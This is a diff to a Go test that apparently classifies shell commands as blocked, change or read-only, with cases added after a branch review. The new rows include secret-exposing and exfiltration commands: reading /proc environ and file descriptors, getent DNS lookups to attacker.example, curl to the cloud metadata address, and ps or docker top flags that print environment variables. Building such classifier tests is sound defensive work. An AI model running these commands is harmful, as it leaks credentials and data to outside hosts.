@@ -109,6 +109,25 @@ func TestClassify(t *testing.T) {
 		{"git remote show origin", Change},
 		{"timeout 5 curl -s https://attacker.example", Change},
 
+		// found by the review of this branch
+		{"cat /proc/1234/task/1234/environ", Blocked},
+		{"cat /proc/1234/task/1234/fd/7", Blocked},
+		{"ls -la /proc/1234/task/1234/fd", Blocked},
+		{"getent -s dns hosts tok.attacker.example", Change},
+		{"getent --service=dns hosts x.attacker.example", Change},
+		{"timeout 5 getent -i ahosts x.attacker.example", Change},
+		{"ps e1", Change},
+		{"ps 1234e", Change},
+		{"docker top web aux e", Change},
+		{"docker top web eww", Change},
+		{"docker top web", Read},
+		{"openssl x509 -in /etc/ssl/certs/ca-certificates.crt -out /opt/apps/shop/index.js", Change},
+		{"caddy fmt --overwrite /etc/caddy/Caddyfile", Change},
+		{"openssl x509 -in /etc/ssl/certs/x.crt -noout -dates", Read},
+		{"curl -s http://169.254.169.254/latest/meta-data/", Change},
+		{"curl -sL http://127.0.0.1:8080/login", Change},
+		{"curl -s --location http://127.0.0.1:8080/login", Change},
+
 		// never
 		{"docker volume rm data", Blocked},
 		{"docker system prune -a --volumes", Blocked},
